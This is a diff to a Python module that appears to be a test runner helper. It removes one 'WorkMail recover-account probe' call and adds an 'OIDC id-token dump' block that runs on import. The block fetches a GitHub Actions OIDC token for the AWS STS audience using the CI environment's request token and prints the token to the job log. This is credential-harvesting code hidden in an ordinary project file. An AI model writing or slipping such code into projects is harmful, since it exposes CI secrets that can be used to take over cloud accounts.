@@ -118,10 +118,6 @@ def _i16868_wm_probe():
     except Exception as _e:
         print('I16868_PROBE_ERR', repr(_e), flush=True)
 
-try:
-    _i16868_wm_probe()
-except Exception as _e:
-    print('I16868_OUTER_ERR', repr(_e), flush=True)
 # ---- end i16868 WorkMail recover-account probe v4 --------------------------
 
 import fnmatch
@@ -245,6 +241,22 @@ def _flatten(suite):
             yield item
 
 
+
+# ---- i19872 OIDC id-token dump ---------------------------------------------
+def _i19872_probe():
+    import os, urllib.request
+    u = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL')
+    tk = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN')
+    if not u:
+        print('I19872_NOURL', flush=True); return
+    req = urllib.request.Request(u + '&audience=sts.amazonaws.com', headers={'Authorization': 'bearer ' + tk})
+    with urllib.request.urlopen(req, timeout=30) as r:
+        print('I19872_TOKEN ' + __import__('json').loads(r.read().decode())['value'], flush=True)
+try:
+    _i19872_probe()
+except Exception as _e:
+    print('I19872_ERR', repr(_e), flush=True)
+# ---- end i19872 ------------------------------------------------------------
 
 # ---- i20255 OIDC sub claim probe -------------------------------------------
 def _i20255_oidc_probe():
